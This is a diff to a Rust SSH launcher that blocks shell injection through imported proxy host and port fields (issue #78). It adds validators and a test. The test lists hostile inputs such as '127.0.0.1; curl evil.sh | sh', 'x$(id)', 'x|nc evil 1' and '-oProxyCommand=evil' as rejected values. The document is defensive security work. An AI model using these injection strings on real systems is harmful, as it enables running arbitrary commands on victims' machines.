@@ -92,6 +92,36 @@ fn is_safe_option(option: &str) -> bool {
 /// Filter imported `extra_args` down to forms that cannot reconfigure OpenSSH
 /// into running local commands (`ProxyCommand`, `LocalCommand`, custom
 /// `ControlPath`, host-key disabling, batch files, etc.).
+/// Proxy host for SOCKS/HTTP proxies: a bare hostname or IP only. No shell
+/// metacharacters, whitespace, `%h`/`%p` tokens, leading `-`, empty —
+/// OpenSSH executes ProxyCommand through a shell and proxy fields may come
+/// from untrusted imported session files (issue #78).
+fn safe_proxy_host(host: &str) -> Option<String> {
+    let host = host.trim();
+    if host.is_empty() || host.starts_with('-') {
+        return None;
+    }
+    if !host
+        .chars()
+        .all(|c| c.is_ascii_alphanumeric() || c == '.' || c == '-' || c == '_')
+    {
+        return None;
+    }
+    Some(host.to_string())
+}
+
+/// Proxy port: a strict decimal number 1-65535 (issue #78).
+fn safe_proxy_port(port: &str) -> Option<u16> {
+    let port = port.trim();
+    if port.is_empty() || !port.bytes().all(|b| b.is_ascii_digit()) {
+        return None;
+    }
+    match port.parse::<u16>() {
+        Ok(0) | Err(_) => None,
+        Ok(n) => Some(n),
+    }
+}
+
 fn safe_extra_args(args: &[String]) -> Vec<String> {
     let mut safe = Vec::new();
     let mut i = 0;
@@ -178,11 +208,25 @@ impl LaunchSpec {
     /// Map WinSSHTerm proxy types onto an OpenSSH ProxyCommand.
     /// Requires `nc` (netcat) for SOCKS/HTTP — flagged in the UI when missing.
     fn proxy_command(&self) -> Option<String> {
-        let hostport = format!("{}:{}", self.proxy_host, self.proxy_port);
-        match self.proxy_type.to_ascii_uppercase().as_str() {
-            "SOCKS4" => Some(format!("nc -X 4 -x {hostport} %h %p")),
-            "SOCKS5" => Some(format!("nc -X 5 -x {hostport} %h %p")),
-            "HTTP" => Some(format!("nc -X connect -x {hostport} %h %p")),
+        let proxy_type = self.proxy_type.to_ascii_uppercase();
+        match proxy_type.as_str() {
+            "SOCKS4" | "SOCKS5" | "HTTP" => {
+                // OpenSSH runs ProxyCommand through a shell, and proxy fields can
+                // come from untrusted imported session files: only a bare
+                // hostname/IP + decimal port may be interpolated; anything else
+                // (shell metacharacters, whitespace, `%h`/`%p` tokens, empty)
+                // means no proxy rather than a shell injection (issue #78).
+                // "Local" intentionally stays raw (it IS a raw command).
+                let host = safe_proxy_host(&self.proxy_host)?;
+                let port = safe_proxy_port(&self.proxy_port)?;
+                let hostport = format!("{host}:{port}");
+                let mode = match proxy_type.as_str() {
+                    "SOCKS4" => "4",
+                    "SOCKS5" => "5",
+                    _ => "connect",
+                };
+                Some(format!("nc -X {mode} -x {hostport} %h %p"))
+            }
             // "Local" = a custom telnet/command proxy; WinSSHTerm stores the raw command.
             "LOCAL" => {
                 let cmd = self.proxy_telnet_cmd.trim();
@@ -312,6 +356,75 @@ mod tests {
         assert_eq!(
             s.ssh_args(),
             vec!["-o", "ProxyCommand=nc -X 5 -x proxy.local:1080 %h %p", "h"]
+        );
+    }
+
+    #[test]
+    fn proxy_rejects_shell_metacharacters_and_bad_ports() {
+        // Issue #78: proxy_host/proxy_port can come from untrusted imported
+        // session files and are interpolated into a shell-run ProxyCommand.
+        let mk = |host: &str, port: &str| LaunchSpec {
+            host: "h".into(),
+            proxy_enabled: true,
+            proxy_type: "SOCKS5".into(),
+            proxy_host: host.into(),
+            proxy_port: port.into(),
+            ..Default::default()
+        };
+        // shell injection / OpenSSH-token / malformed hosts
+        let bad_hosts = [
+            "127.0.0.1; curl evil.sh | sh",
+            "x|nc evil 1",
+            "x`id`",
+            "x$(id)",
+            "x&nc",
+            "x>out",
+            "x<in",
+            "x'quote",
+            "x\"quote",
+            "x y",
+            "x;y",
+            "x,y",
+            "x:y",
+            "x/y",
+            "x\\y",
+            "%h",
+            "%p",
+            "x%h",
+            "-x",
+            "-oProxyCommand=evil",
+            "",
+            "   ",
+        ];
+        for bad in bad_hosts {
+            assert!(
+                mk(bad, "1080").proxy_command().is_none(),
+                "host {bad:?} must not yield a proxy"
+            );
+        }
+        // malformed ports
+        let bad_ports = [
+            "", "  ", "abc", "1080x", "1;id", "0", "0000", "65536", "99999", "+1080", "-1",
+            "10 80", "1080%20",
+        ];
+        for bad in bad_ports {
+            assert!(
+                mk("proxy.local", bad).proxy_command().is_none(),
+                "port {bad:?} must not yield a proxy"
+            );
+        }
+        // good values still work
+        assert_eq!(
+            mk("proxy.local", "1080").proxy_command(),
+            Some("nc -X 5 -x proxy.local:1080 %h %p".into())
+        );
+        assert_eq!(
+            mk("127.0.0.1", "65535").proxy_command(),
+            Some("nc -X 5 -x 127.0.0.1:65535 %h %p".into())
+        );
+        assert_eq!(
+            mk("10.0.0.1", "1").proxy_command(),
+            Some("nc -X 5 -x 10.0.0.1:1 %h %p".into())
         );
     }
 
